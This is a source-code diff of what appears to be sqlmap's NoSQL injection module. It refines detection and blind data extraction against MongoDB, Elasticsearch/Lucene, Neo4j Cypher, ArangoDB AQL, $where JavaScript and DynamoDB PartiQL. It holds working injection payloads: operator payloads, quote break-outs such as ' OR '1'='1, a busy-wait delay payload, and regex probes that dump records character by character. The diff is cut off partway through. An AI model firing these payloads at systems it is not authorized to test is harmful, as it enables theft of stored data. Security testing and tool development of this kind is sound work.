@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -15,17 +15,29 @@ from collections import OrderedDict
 from lib.core.common import beep
 from lib.core.common import randomStr
 from lib.core.common import removeReflectiveValues
+from lib.core.common import urldecode
+from lib.core.common import urlencode
+from lib.core.compat import RecursionError
 from lib.core.convert import getUnicode
-from lib.utils.nonsql import userDecision
-from lib.utils.nonsql import sqlErrorPresent
 from lib.utils.nonsql import blockedStatus
-from lib.utils.nonsql import ratio as _ratio
-from lib.utils.nonsql import userOracleActive
-from lib.utils.nonsql import InconclusiveError
+from lib.utils.nonsql import customPostOriginalValue
+from lib.utils.nonsql import customPostPayload
+from lib.utils.nonsql import evaluated
 from lib.utils.nonsql import INCONCLUSIVE_MARK
+from lib.utils.nonsql import InconclusiveError
+from lib.utils.nonsql import quote as _quote
+from lib.utils.nonsql import ratio as _ratio
+from lib.utils.nonsql import reportFinding
+from lib.utils.nonsql import reportRecords
+from lib.utils.nonsql import reportText
+from lib.utils.nonsql import sqlErrorPresent
+from lib.utils.nonsql import twinOperands
+from lib.utils.nonsql import userDecision
+from lib.utils.nonsql import userOracleActive
 from thirdparty import six
 from lib.utils.nonsql import resolveBit
 from lib.utils.nonsql import stripReflection
+from lib.utils.nonsql import skipParameter
 from lib.core.data import conf
 from lib.core.data import kb
 from lib.core.data import logger
@@ -56,21 +68,30 @@ NOSQL_DUMP_LIMIT = 4096
 # back only alongside real URI-marker (`*`) path mutation through sqlmap's URI machinery.
 NOSQL_PLACES = (PLACE.GET, PLACE.POST, PLACE.CUSTOM_POST, PLACE.COOKIE)
 
-# Lucene regexp metacharacters (Elasticsearch/Solr) requiring escaping in built patterns
-LUCENE_META = set('.?+*|(){}[]"\\/')
+# Lucene regexp metacharacters (Elasticsearch/Solr) requiring escaping in built patterns (Note: '#@&<>~' are
+# the optional operators, turned on by default - e.g. an unescaped '@' stands for "any string")
+LUCENE_META = set('.?+*|(){}[]"\\/#@&<>~')
 
 # Java regexp metacharacters (Cypher/AQL =~) requiring escaping in built patterns
 JAVA_META = set('.?+*|(){}[]^$\\/')
 
+# Regexp for the rest of the value having the given number of characters (Note: '.' does not match new lines)
+VALUE_TAIL = "[\\s\\S]{%d}$"
+
 # Engines detectable through a syntax-breaking probe but lacking a clean substring oracle for blind
 # extraction (mapped from recognizable error-message fragments - not product names - to back-end name)
 ERROR_SIGNATURES = (
-    ("Cassandra", ("no viable alternative at input", "org.apache.cassandra", "com.datastax", "invalidrequestexception")),
+    ("Cassandra", ("no viable alternative at input", "mismatched character", "org.apache.cassandra", "com.datastax", "invalidrequestexception")),
     ("Redis", ("wrongtype operation", "err error compiling script", "err error running script", "@user_script", "replyerror")),
     ("Memcached", ("client_error bad", "server_error object too large")),
     ("InfluxDB", ("error parsing query", "unable to parse")),
     ("HBase/Phoenix", ("org.apache.phoenix", "phoenixparserexception", "org.apache.hadoop.hbase")),
 )
+
+# Placeholder for a recovered character outside of the printable-ASCII range (rendered as '?') and the regexp
+# that matches it - a literal '?' in the known prefix would make the probes for all the following ones fail
+UNKNOWN_CHAR = '\x00'
+UNKNOWN_CHAR_REGEX = "[^ -~]"
 
 _UNSET = object()
 
@@ -89,28 +110,33 @@ _sqlErrorSeen = False
 # constraint pins it, or the walk keys on a unique per-record id like a Neo4j node id). When False the
 # recovered fields may come from DIFFERENT matching documents, so the output is labelled representative
 # rather than presented as one coherent document.
+# `tail` is the regexp for the rest of the value (after the character being recovered), with respect to its length.
 # `falseModel` is the always-FALSE (never-match) page, calibrated alongside `template` (the always-true
 # page). Content-based blind extraction classifies each bit RELATIVE to BOTH models (shared resolveBit),
 # so an unrelated usable page (session-expired / CAPTCHA / soft-WAF / validation) leans to neither and is
 # INCONCLUSIVE rather than a fabricated false bit. When a false model cannot be calibrated, content
 # extraction is DISABLED for that vector (never silently one-sided).
-Vector = namedtuple("Vector", ("dbms", "fetch", "lengthValue", "charValue", "template", "bypass", "truth", "dump", "bound", "falseModel"))
-Vector.__new__.__defaults__ = (None, None, None, None, True, None)
+Vector = namedtuple("Vector", ("dbms", "fetch", "lengthValue", "charValue", "template", "bypass", "truth", "dump", "bound", "falseModel", "tail"))
+Vector.__new__.__defaults__ = (None, None, None, None, True, None, VALUE_TAIL)
 
 
 def _encode(value):
-    return _urllib.parse.quote(value, safe="")
+    return _quote(value)
+
+def _escape(value, meta):
+    return "".join(UNKNOWN_CHAR_REGEX if _ == UNKNOWN_CHAR else ("\\" + _ if _ in meta else _) for _ in value)
 
 def _lucene(value):
-    return "".join(("\\" + _ if _ in LUCENE_META else _) for _ in value)
+    return _escape(value, LUCENE_META)
 
 def _javaEscape(value):
-    return "".join(("\\" + _ if _ in JAVA_META else _) for _ in value)
+    return _escape(value, JAVA_META)
 
 def _quoted(regex):
     # double every backslash so a regexp survives a single-quoted string literal (Cypher/AQL/N1QL),
     # whose own backslash processing would otherwise strip one level before the engine parses it
-    return regex.replace("\\", "\\\\")
+    # (Note: a quote would terminate the literal, hence its regexp escape sequence)
+    return regex.replace("'", "\\x27").replace("\\", "\\\\")
 
 def _isJsonBody():
     return kb.postHint in (POST_HINT.JSON, POST_HINT.JSON_LIKE)
@@ -256,8 +282,7 @@ def _jsonLocateValues(body, key):
                 span = _jsonValueSpan(body, k + 1)
                 if span:
                     spans.append(span)
-                    i = span[1]                     # continue past the value to find other occurrences
-                    prevSig = "v"
+                    i, prevSig = k + 1, ":"         # continue inside the value to find other (also nested) occurrences
                     continue
             prevSig, i = c, end
             continue
@@ -272,8 +297,7 @@ def _jsonLocateValues(body, key):
                 span = _jsonValueSpan(body, k + 1)
                 if span:
                     spans.append(span)
-                    i = span[1]
-                    prevSig = "v"
+                    i, prevSig = k + 1, ":"
                     continue
             prevSig = "w"
             continue
@@ -297,14 +321,16 @@ def _jsonRawReplace(body, parameter, jsonValue):
     return body[:start] + json.dumps(jsonValue) + body[end:]
 
 def _delim(place):
-    # parameter delimiter for the place: ';' for cookies (per --cookie-del), '&' otherwise
-    return (conf.cookieDel or ';') if place == PLACE.COOKIE else '&'
+    # parameter delimiter for the place: ';' for cookies (per --cookie-del), '&' otherwise (per --param-del)
+    return (conf.cookieDel or ';') if place == PLACE.COOKIE else (conf.paramDel or '&')
 
 def _originalValue(place, parameter):
+    if place == PLACE.CUSTOM_POST:
+        return customPostOriginalValue(place, parameter)
     for segment in conf.parameters[place].split(_delim(place)):
         name, _, value = segment.partition('=')
         if name.strip() == parameter:
-            return value
+            return urldecode(value, convall=True, spaceplus=place != PLACE.COOKIE)     # Note: encoded (back) in _send()
     return conf.paramDict.get(place, {}).get(parameter) or ""
 
 def _replaceSegment(place, parameter, segment):
@@ -335,9 +361,6 @@ def _send(place, parameter, segment=None, jsonValue=_UNSET):
     skipUrlEncode = conf.skipUrlEncode
     conf.skipUrlEncode = True
 
-    if conf.delay:
-        time.sleep(conf.delay)
-
     try:
         kwargs = {"raise404": False, "silent": True}
 
@@ -350,15 +373,30 @@ def _send(place, parameter, segment=None, jsonValue=_UNSET):
             # falls back to a form serializer. When the exact property cannot be located, SKIP the probe
             # rather than send a corrupted body (a fabricated diff would be a false positive).
             payload = _jsonRawReplace(conf.data, parameter, jsonValue)
+            if payload is None:     # Note: e.g. custom injection mark (*) inside of the value
+                token = randomStr(16)
+                payload = customPostPayload(place, parameter, token) if place == PLACE.CUSTOM_POST else None
+                if payload is not None:
+                    payload = re.sub(r"([\"']?)%s\1" % token, lambda match: json.dumps(jsonValue), payload)
             if payload is None:
                 logger.debug("NoSQL: JSON property '%s' not locatable in the body; skipping probe" % _jsonKey(parameter))
+                return None
+            kwargs["post"] = payload
+        elif place == PLACE.CUSTOM_POST:
+            # Note: operator objects (e.g. MongoDB) can't be expressed inside of a generic body (e.g. XML)
+            payload = customPostPayload(place, parameter, jsonValue) if isinstance(jsonValue, six.string_types) else None
+            if payload is None:
                 return None
             kwargs["post"] = payload
         elif place == PLACE.COOKIE:
             payload = kwargs["cookie"] = _replaceSegment(place, parameter, segment)
         else:
             payload = _replaceSegment(place, parameter, segment)
-            kwargs["post" if place in (PLACE.POST, PLACE.CUSTOM_POST) else "get"] = payload
+            if place == PLACE.GET:
+                # Note: GET parameters are kept decoded (e.g. sibling 'name=John Smith'), while a raw space makes the request line invalid
+                kwargs["get"] = urlencode(payload, safe="%%&=-_%s" % (conf.paramDel or ""), limit=True)
+            else:
+                kwargs["post"] = payload
 
         logger.log(CUSTOM_LOGGING.PAYLOAD, _urllib.parse.unquote(payload))     # readable, surfaced at -v 3 like a regular sqlmap payload
         page, _, _lastCode = Request.getPage(**kwargs)
@@ -419,15 +457,17 @@ def _boolean(truthy, falsy):
     content divergence - i.e. the payload reached and influenced the back-end - else None"""
 
     truePage = truthy()
-    if not truePage or _isError(truePage):      # an error/blocked response is never a valid template
+    if truePage is None or _isError(truePage):      # an error/blocked response is never a valid template
         return None
-    if _ratio(truePage, truthy()) <= UPPER_RATIO_BOUND:     # the TRUE side must independently reproduce
+    truePage2 = truthy()
+    if truePage2 is None or _isError(truePage2) or _ratio(truePage, truePage2) <= UPPER_RATIO_BOUND:     # the TRUE side must independently reproduce
         return None
 
     falsePage = falsy()
-    if not falsePage or _isError(falsePage):    # a false-side error must not pass as "divergence"
+    if falsePage is None or _isError(falsePage):    # a false-side error must not pass as "divergence"
         return None
-    if _ratio(falsePage, falsy()) <= UPPER_RATIO_BOUND:     # the FALSE side must independently reproduce too
+    falsePage2 = falsy()
+    if falsePage2 is None or _isError(falsePage2) or _ratio(falsePage, falsePage2) <= UPPER_RATIO_BOUND:     # the FALSE side must independently reproduce too
         return None
 
     # with an explicit user oracle (--string/--not-string/--regexp), require the true page to classify
@@ -445,38 +485,51 @@ def _reproduced(sendFn):
     None when it is unusable or not reproducible. Used to calibrate the false model each content vector
     carries so extraction classifies bits relative to BOTH models (else extraction is disabled)."""
     p1 = sendFn()
-    if not p1 or _isError(p1):
+    if p1 is None or _isError(p1):
         return None
-    if _ratio(p1, sendFn()) <= UPPER_RATIO_BOUND:
+    p2 = sendFn()
+    if p2 is None or _isError(p2) or _ratio(p1, p2) <= UPPER_RATIO_BOUND:
         return None
     return p1
+
+def _proven(truthy, falsy, twin):
+    """Same as _boolean(), while requiring that a further (textually different) pair acts the same"""
+
+    template = _boolean(truthy, falsy)
+    return template if template is not None and evaluated(template, falsy() or "", twin, _isError) else None
+
+def _provenBreakout(place, parameter, truePayload, falsePayload, template):
+    """Same as _proven() for payloads with a break-out, where `template` takes the operands of a comparison"""
+
+    def twin():
+        first, second = twinOperands()
+        return _fetchValue(place, parameter, template % (first, second)), _fetchValue(place, parameter, template % (second, first))
+
+    return _proven(lambda: _fetchValue(place, parameter, truePayload), lambda: _fetchValue(place, parameter, falsePayload), twin)
 
 def _detectMongo(place, parameter):
     # $ne (matches everything) vs $in [sentinel] (matches nothing); $gt '' (matches any string) is a
     # fallback always-true for apps that filter $ne but not the comparison operators
-    return _boolean(lambda: _fetch(place, parameter, "$ne", NOSQL_SENTINEL), lambda: _fetch(place, parameter, "$in", NOSQL_SENTINEL, isArray=True)) \
-        or _boolean(lambda: _fetch(place, parameter, "$gt", ""), lambda: _fetch(place, parameter, "$in", NOSQL_SENTINEL, isArray=True))
+    falsy = lambda: _fetch(place, parameter, "$in", NOSQL_SENTINEL, isArray=True)
+    template = _proven(lambda: _fetch(place, parameter, "$ne", NOSQL_SENTINEL), falsy, lambda: (_fetch(place, parameter, "$nin", randomStr(10), isArray=True), _fetch(place, parameter, "$eq", randomStr(10))))
+    return template if template is not None else _proven(lambda: _fetch(place, parameter, "$gt", ""), falsy, lambda value="!": (_fetch(place, parameter, "$gte", value + randomStr(5)), _fetch(place, parameter, "$lt", value + randomStr(5))))
 
 def _detectES(place, parameter):
     # '*' (matches everything) vs a literal sentinel (matches nothing) is a cheap FIRST-PASS trigger,
     # but on its own it is NOT proof of injection: many search APIs treat '*' as a wildcard by design.
-    template = _boolean(lambda: _fetchValue(place, parameter, '*'), lambda: _fetchValue(place, parameter, NOSQL_SENTINEL))
-    if not template:
-        return None
     # STRUCTURAL proof the value is parsed as a Lucene query_string (not used as a literal search term):
-    # boolean operators the parser evaluates - `(NOT <rand>)` matches all, `(<rand> AND NOT <rand>)`
+    # boolean operators the parser evaluates - `(* NOT (<rand> AND <rand>))` matches all (Note: nested NOT on its own matches nothing in Solr), `(<rand> AND (* NOT <rand>))`
     # matches nothing - whereas a plain wildcard-search box treats both as a literal string (no divergence).
-    if not _confirm(place, parameter, "(NOT %s)" % NOSQL_SENTINEL, "(%s AND NOT %s)" % (NOSQL_SENTINEL, NOSQL_SENTINEL)):
-        return None
-    return template
+    twin = lambda: tuple(_fetchValue(place, parameter, template % (NOSQL_SENTINEL, randomStr(10, lowercase=True))) for template in ("(* NOT (%s AND %s))", "(%s AND (* NOT %s))"))
+    return _proven(lambda: _fetchValue(place, parameter, '*'), lambda: _fetchValue(place, parameter, NOSQL_SENTINEL), twin)
 
 def _detectCypher(place, parameter):
     # single-quote break-out: OR '1'='1' (true) vs OR '1'='2' (false)
-    return _boolean(lambda: _fetchValue(place, parameter, NOSQL_SENTINEL + "' OR '1'='1"), lambda: _fetchValue(place, parameter, NOSQL_SENTINEL + "' OR '1'='2"))
+    return _provenBreakout(place, parameter, NOSQL_SENTINEL + "' OR '1'='1", NOSQL_SENTINEL + "' OR '1'='2", NOSQL_SENTINEL + "' OR '%s'>'%s")
 
 def _detectAQL(place, parameter):
     # single-quote break-out: || '1'=='1 (true) vs || '1'=='2 (false)
-    return _boolean(lambda: _fetchValue(place, parameter, NOSQL_SENTINEL + "' || '1'=='1"), lambda: _fetchValue(place, parameter, NOSQL_SENTINEL + "' || '1'=='2"))
+    return _provenBreakout(place, parameter, NOSQL_SENTINEL + "' || '1'=='1", NOSQL_SENTINEL + "' || '1'=='2", NOSQL_SENTINEL + "' || '%s'>'%s")
 
 def _detectNumeric(place, parameter):
     # unquoted (numeric-context) boolean break-out for SQL-like back-ends: OR/AND (Cypher/N1QL) or
@@ -486,8 +539,8 @@ def _detectNumeric(place, parameter):
     if not value.isdigit():
         return None
 
-    template = _boolean(lambda: _fetchValue(place, parameter, "%s OR 1=1" % value), lambda: _fetchValue(place, parameter, "%s AND 1=2" % value))
-    if template:
+    template = _provenBreakout(place, parameter, "%s OR 1=1" % value, "%s AND 1=2" % value, "-1 OR %s>%s")
+    if template is not None:
         # CRITICAL: `OR 1=1`/`AND 1=2` is IDENTICAL to classic SQL injection, so a bare divergence here
         # is AMBIGUOUS - a plain SQL-injectable numeric parameter diverges exactly the same way. It is a
         # NoSQL finding ONLY when an engine-SPECIFIC primitive (one no SQL back-end implements) ALSO
@@ -506,8 +559,8 @@ def _detectNumeric(place, parameter):
             return None
         return dbms, template, "%s OR 1=1" % value
 
-    template = _boolean(lambda: _fetchValue(place, parameter, "%s || 1==1" % value), lambda: _fetchValue(place, parameter, "%s && 1==2" % value))
-    if template:
+    template = _provenBreakout(place, parameter, "%s || 1==1" % value, "%s && 1==2" % value, "-1 || %s>%s")
+    if template is not None:
         # AQL `||`/`&&`/`==`; a PIPES_AS_CONCAT SQL engine can partly mimic `||`, so require a positive
         # AQL-specific primitive from the battery (functions SQL lacks: two-arg LIKE, CONTAINS, LENGTH, REGEX_TEST)
         if _confirmBattery(place, parameter,
@@ -524,7 +577,7 @@ def _detectError(place, parameter):
     normal = _fetchValue(place, parameter, original)
     broken = _fetchValue(place, parameter, original + "'")
 
-    if not normal or not broken or _ratio(normal, broken) >= UPPER_RATIO_BOUND:   # None broken -> no crash on .lower()
+    if normal is None or broken is None or _ratio(normal, broken) >= UPPER_RATIO_BOUND:   # None broken -> no crash on .lower()
         return None
 
     for engine, tokens in ERROR_SIGNATURES:
@@ -560,14 +613,15 @@ def _fingerprintLucene(place, parameter):
         # most commonly Elasticsearch, but Solr/OpenSearch/Lucene share the syntax)
         return "Lucene query_string-compatible back-end"
 
-def _constraint(place, parameter, eq='=', conj=" AND ", prefix="u."):
+def _constraint(place, parameter, eq='=', conj=" AND ", prefix="u.", quote=None, segments=None):
     """Re-expresses sibling parameters as query constraints (field == parameter name) so extraction
     stays bound to the originally matched record. `prefix`/`eq`/`conj` adapt the per-dialect syntax
-    (Cypher: 'u.'/'='/' AND '; AQL: 'u.'/'=='/' && '; $where JS: 'this.'/'=='/'&&')"""
+    (Cypher: 'u.'/'='/' AND '; AQL: 'u.'/'=='/' && '; $where JS: 'this.'/'=='/'&&'). `quote` overrides
+    the default single-quote/backslash escaping for dialects with a different literal syntax."""
 
     parts = []
 
-    for segment in conf.parameters[place].split(_delim(place)):
+    for segment in segments or conf.parameters[place].split(_delim(place)):
         if '=' not in segment:
             continue
         name, _, value = segment.partition('=')
@@ -581,10 +635,23 @@ def _constraint(place, parameter, eq='=', conj=" AND ", prefix="u."):
             continue
         # escape the literal so a quote/backslash in the value cannot break out of the single-quoted
         # string and alter/invalidate the predicate (Cypher/AQL/$where-JS all single-quote + backslash)
-        literal = value.replace("\\", "\\\\").replace("'", "\\'")
+        literal = quote(value) if quote is not None else value.replace("\\", "\\\\").replace("'", "\\'")
         parts.append("%s%s%s'%s'" % (prefix, name, eq, literal))
 
     return (conj.join(parts) + conj) if parts else ""
+
+def _binding(place, parameter, holds, *args, **kwargs):
+    """Returns the constraint for which `holds` proves that it matches a record. Sibling parameters come first (e.g. they match
+    nothing in case of a wrong password), then the original value of the parameter itself, while an empty one means that there is none"""
+
+    value = _originalValue(place, parameter)
+    own = _constraint(place, None, *args, segments=["%s=%s" % (parameter, value)], **kwargs) if value else ""
+
+    for candidate in (_constraint(place, parameter, *args, **kwargs), own):
+        if candidate and holds(candidate):
+            return candidate
+
+    return ""
 
 def _confirm(place, parameter, truePayload, falsePayload):
     # disambiguates dialects that share the same break-out syntax by probing a dialect-specific
@@ -657,6 +724,7 @@ def _contentBit(fetchFn, value, trueModel, falseModel=None, retries=_NOSQL_RETRI
 def _timedResponse(place, parameter, payload):
     """Return (elapsed_seconds, usable) for a timing probe. `usable` is False for a transport failure or
     a blocked/error response, so a WAF-induced delay can never be read as a true timing bit."""
+    payload = payload.replace("__c", "_%s" % randomStr(lowercase=True))     # Note: server can keep the (JS) scope between the requests, where the used counter would prevent any further delay
     start = time.time()
     page = _fetchValue(place, parameter, payload)
     elapsed = time.time() - start
@@ -668,7 +736,7 @@ def _timedBit(place, parameter, payload, threshold, retries=_NOSQL_RETRIES):
     True; clearly below threshold-margin is False; a reading NEAR the threshold (or an unusable one) is
     RE-SAMPLED, and if it never separates cleanly the bit aborts (InconclusiveError) rather than being
     guessed. A blocked/error response is never counted as a (slow) true bit."""
-    margin = max(0.5, conf.timeSec * 0.25)
+    margin = conf.timeSec * 0.25    # Note: has to be lower than the half of the delay (i.e. threshold), as otherwise nothing can be true
     for _attempt in range(retries + 2):
         elapsed, usable = _timedResponse(place, parameter, payload)
         if not usable:
@@ -695,8 +763,9 @@ def _whereDelay(condition):
     return "%s' || (function(d){if(typeof __c=='undefined'){__c=0;}if(__c<1&&(%s)){__c=1;var t=new Date().getTime();while(new Date().getTime()-t<%d){}}return false})(this) || '1'=='2" % (NOSQL_SENTINEL, condition, int(conf.timeSec * 1000))
 
 def _detectWhere(place, parameter):
-    # An unconditional-delay payload must run ~conf.timeSec slower than the baseline - and do so TWICE,
-    # from USABLE responses, to reject a one-off jitter spike - while a non-delaying control stays fast.
+    # An unconditional-delay payload must run ~conf.timeSec slower than the baseline - and do so repeatedly,
+    # from USABLE responses, to reject jitter spikes - while the same payload with a false condition stays
+    # fast. Those are interleaved, as otherwise an occasionally slow server passes the test by a chance.
     # Every measurement is (elapsed, usable): a delayed BLOCKED/failed response (WAF/5xx) is NOT a valid
     # slow sample, so a soft-blocking WAF can no longer establish a time-based $where finding.
     baseDt, baseUsable = _timedResponse(place, parameter, _originalValue(place, parameter) or "1")
@@ -706,13 +775,13 @@ def _detectWhere(place, parameter):
 
     def slow():
         dt, usable = _timedResponse(place, parameter, _whereDelay("true"))
-        return usable and dt > threshold
+        return usable and dt > threshold and dt >= conf.timeSec * 0.95     # Note: delay itself lasts for (at least) conf.timeSec
 
-    def fastControl():
-        dt, usable = _timedResponse(place, parameter, "%s' || '1'=='2" % NOSQL_SENTINEL)
+    def fast():
+        dt, usable = _timedResponse(place, parameter, _whereDelay("false"))
         return usable and dt <= threshold
 
-    if slow() and slow() and fastControl():
+    if all(slow() and fast() for _ in xrange(3)):
         return threshold
     return None
 
@@ -742,7 +811,7 @@ def _whereDump(place, parameter, bound, threshold):
             name = _whereField(place, parameter, bound, "Object.keys(d)[%d]" % index, threshold, strict=True)
         except InconclusiveError:
             partial = True                          # inconclusive NEXT field name != end of fields
-            logger.warning("$where field enumeration became inconclusive at index %d; dump is PARTIAL" % index)
+            logger.warning("$where field enumeration became inconclusive at index %d, so the dump is partial" % index)
             break
         if not name:                                # genuine end (no more keys)
             break
@@ -752,18 +821,25 @@ def _whereDump(place, parameter, bound, threshold):
         logger.info("retrieved: %s='%s'" % (name, values[-1]))
 
     if partial:
-        logger.warning("$where document dump is INCOMPLETE (field enumeration aborted)")
+        logger.warning("$where document dump is incomplete (field enumeration aborted)")
     # NOT bound: a $where key-walk is not pinned to a native _id, so with a loose/absent constraint the
     # keys and values can come from different matching documents. `complete` = not partial.
     return (columns, [values], False, not partial) if columns else None
 
 def _classChar(ordinal):
     char = chr(ordinal)
-    return ("\\" + char) if char in "]\\^-" else char       # escape the char-class metacharacters
+    # escape the char-class metacharacters (Note: '[' opens a nested class in Java/ICU, while '/' ends a Lucene regexp)
+    return ("\\" + char) if char in "[]\\^-/" else char
 
 def _klass(low, high):
     # a regexp character class spanning the codepoints [low, high] (single member when low == high)
-    return "[%s]" % _classChar(low) if low == high else "[%s-%s]" % (_classChar(low), _classChar(high))
+    retVal = ""
+
+    while low < high and _classChar(low) != chr(low):   # Note: escaped character at the start of a range is not supported by (newer) Lucene, where it is being taken as a separate character
+        retVal += _classChar(low)
+        low += 1
+
+    return "[%s%s]" % (retVal, _classChar(low) if low == high else "%s-%s" % (_classChar(low), _classChar(high)))
 
 def _propLiteral(name):
     return "'%s'" % name.replace("\\", "\\\\").replace("'", "\\'")
@@ -775,7 +851,7 @@ def _enumField(place, parameter, template, payloadFor, strict=False, falseModel=
     response) enables relative true/false classification so an unrelated page is UNKNOWN, not false."""
 
     return _extract(template, lambda value: _fetchValue(place, parameter, value),
-                    lambda n: payloadFor(".{%d,}" % n),
+                    lambda n: payloadFor("(?s).{%d,}" % n),
                     lambda known, klass: payloadFor(_quoted(_javaEscape(known) + klass)),
                     strict=strict, falseModel=falseModel)
 
@@ -791,8 +867,8 @@ def _enumDump(place, parameter, makePayload, keysExpr, valueExpr):
     # is DISABLED (return None) - it must never run _enumField with falseModel=None in a live dump.
     template = _reproduced(lambda: _fetchValue(place, parameter, makePayload(keysExpr(0), ".*")))
     falseModel = _reproduced(lambda: _fetchValue(place, parameter, makePayload(keysExpr(0), NOSQL_SENTINEL)))
-    if not template or not falseModel or _ratio(template, falseModel) > UPPER_RATIO_BOUND:
-        logger.debug("NoSQL dump disabled: could not calibrate separable true/false models")
+    if template is None or falseModel is None or _ratio(template, falseModel) > UPPER_RATIO_BOUND:
+        logger.debug("NoSQL dump disabled: true and false responses are not reliably distinguishable")
         return None
 
     columns, values, partial = [], [], False
@@ -801,7 +877,7 @@ def _enumDump(place, parameter, makePayload, keysExpr, valueExpr):
             name = _enumField(place, parameter, template, lambda rb, i=index: makePayload(keysExpr(i), rb), strict=True, falseModel=falseModel)
         except InconclusiveError:
             partial = True                          # inconclusive NEXT field name != end of fields
-            logger.warning("field enumeration became inconclusive at index %d; dump is PARTIAL" % index)
+            logger.warning("field enumeration became inconclusive at index %d, so the dump is partial" % index)
             break
         if not name:                                # genuine end (no more keys)
             break
@@ -811,7 +887,7 @@ def _enumDump(place, parameter, makePayload, keysExpr, valueExpr):
         logger.info("retrieved: %s='%s'" % (name, values[-1]))
 
     if partial:
-        logger.warning("document dump is INCOMPLETE (field enumeration aborted before end)")
+        logger.warning("document dump is incomplete (field enumeration aborted before the end)")
     # NOT bound by default: the caller's makePayload uses only a sibling `constraint` (which may match
     # many records). A caller that pins a NATIVE id per record (e.g. _cypherDump's id(u)=k) marks its
     # own result bound. `complete` = not partial.
@@ -828,7 +904,7 @@ def _cypherDump(place, parameter):
     # session-expired / soft-WAF page) leans to NEITHER and is INCONCLUSIVE, never fabricated as "exists".
     absentModel = _reproduced(lambda: fetch("%s' OR '1'='2" % NOSQL_SENTINEL))
     presentModel = _reproduced(lambda: fetch("%s' OR '1'='1" % NOSQL_SENTINEL))
-    if not absentModel or not presentModel or _ratio(presentModel, absentModel) > UPPER_RATIO_BOUND:
+    if absentModel is None or presentModel is None or _ratio(presentModel, absentModel) > UPPER_RATIO_BOUND:
         return None                                     # not separable / not usable -> cannot dump safely
 
     # a numeric condition opens no string, so balance the app's trailing quote with a tautology; `exists`
@@ -867,7 +943,7 @@ def _cypherDump(place, parameter):
             if nodeId is None:
                 break
             record = _enumDump(place, parameter,
-                               lambda expr, rb, k=nodeId: "%s' OR id(u)=%d AND %s =~ '^%s.*" % (NOSQL_SENTINEL, k, expr, rb),
+                               lambda expr, rb, k=nodeId: "%s' OR id(u)=%d AND %s =~ '(?s)^%s.*" % (NOSQL_SENTINEL, k, expr, rb),
                                lambda i: "keys(u)[%d]" % i, lambda n: "toString(u[%s])" % _propLiteral(n))
             if record:
                 cols, values, _b, recComplete = record         # each field bound to the SAME node by id(u)=k
@@ -877,33 +953,37 @@ def _cypherDump(place, parameter):
                     complete = False
             lastId = nodeId
         else:
-            logger.warning("hit the NOSQL_MAX_RECORDS (%d) cap; some records may be omitted" % NOSQL_MAX_RECORDS)
+            logger.warning("reached the limit of %d records, some records might be omitted" % NOSQL_MAX_RECORDS)
             complete = False
     except InconclusiveError:
         # the node-id walk hit a persistently unusable oracle: stop and return what was recovered so
         # far (partial) rather than fabricate node existence from failed requests
         complete = False
-        logger.warning("Cypher record walk aborted (oracle inconclusive); returning %d record(s) recovered so far" % len(records))
+        logger.warning("Cypher record enumeration aborted (inconclusive responses), returning %d record(s) retrieved so far" % len(records))
 
     # BOUND: every field of every record was pinned to a unique native node id (id(u)=k)
     return (columns, [[row.get(_, "") for _ in columns] for row in records], True, complete) if records else None
+
+def _partiqlQuote(value):
+    return value.replace("'", "''")              # PartiQL escapes a single quote by doubling it
 
 def _partiqlValue(place, parameter, bind, field):
     """Blind extraction of `field` for the bound record on a DynamoDB PartiQL point. PartiQL has no
     regexp, so each character is recovered by an ordered string comparison (field >= 'prefix'+char),
     bisected over the printable-ASCII range. Returns the value or None"""
 
-    quote = lambda value: value.replace("'", "''")              # PartiQL escapes a single quote by doubling it
+    quote = _partiqlQuote
     fetch = lambda payload: _fetchValue(place, parameter, payload)
     template = _reproduced(lambda: fetch("%s' OR %s%s >= '" % (NOSQL_SENTINEL, bind, field)))   # field >= '' -> match (TRUE model)
     # FALSE model: `... OR '1'='2` never matches (the bound record is absent), so each comparison bit is
     # classified relative to BOTH models; without it a session-expired/soft-WAF page would become a false
     # bit. Cannot calibrate both -> disable extraction rather than one-side.
     falseModel = _reproduced(lambda: fetch("%s' OR '1'='2" % NOSQL_SENTINEL))
-    if not template or not falseModel or _ratio(template, falseModel) > UPPER_RATIO_BOUND:
+    if template is None or falseModel is None or _ratio(template, falseModel) > UPPER_RATIO_BOUND:
         return None
 
     truth = lambda value: _contentBit(lambda v: fetch("%s' OR %s%s >= '%s" % (NOSQL_SENTINEL, bind, field, quote(v))), value, template, falseModel)
+    truthBegins = lambda value: _contentBit(lambda v: fetch("%s' OR %sbegins_with(%s, '%s') AND 'a' >= 'a" % (NOSQL_SENTINEL, bind, field, quote(v))), value, template, falseModel)
 
     try:
         retVal = ""
@@ -917,9 +997,12 @@ def _partiqlValue(place, parameter, bind, field):
                     lo = mid
                 else:
                     hi = mid - 1
+            if lo == NOSQL_CHAR_MAX and not truthBegins(retVal + chr(NOSQL_CHAR_MAX)):
+                logger.warning("PartiQL extraction aborted for a value containing a character outside the printable-ASCII range")
+                return None
             retVal += chr(lo)
     except InconclusiveError:
-        logger.warning("PartiQL extraction aborted for a value (oracle inconclusive after retries)")
+        logger.warning("PartiQL extraction aborted for a value (responses still inconclusive after retries)")
         return None
 
     return retVal or None
@@ -928,7 +1011,7 @@ def _partiqlDump(place, parameter, key):
     """DynamoDB PartiQL: comparison-extract the injected field, bound to its record by sibling
     parameters (PartiQL exposes no key-enumeration, so the dumpable field is the injected one)"""
 
-    bind = _constraint(place, parameter, "=", " AND ", prefix="")
+    bind = _constraint(place, parameter, "=", " AND ", prefix="", quote=_partiqlQuote)
     if not bind:                                                # need a sibling to pin a single record
         return None
     value = _partiqlValue(place, parameter, bind, key)
@@ -936,7 +1019,7 @@ def _partiqlDump(place, parameter, key):
     # established -> representative (the recovered value could belong to any record matching `bind`)
     return ([key], [[value]], False, True) if value is not None else None
 
-def _extract(template, fetchFn, lengthValue, charValue, truthFn=None, strict=False, falseModel=None):
+def _extract(template, fetchFn, lengthValue, charValue, truthFn=None, strict=False, falseModel=None, tail=VALUE_TAIL):
     """Blind value recovery: binary-searches the length, then bisects each character's codepoint over
     the printable-ASCII range using regexp character-class ranges (sqlmap-style inference, ~log2(range)
     requests per character instead of a linear scan - far smaller WAF/log footprint). lengthValue(n)
@@ -971,15 +1054,21 @@ def _extract(template, fetchFn, lengthValue, charValue, truthFn=None, strict=Fal
         debugMsg = "retrieving the value (%d characters)" % low
         logger.debug(debugMsg)
 
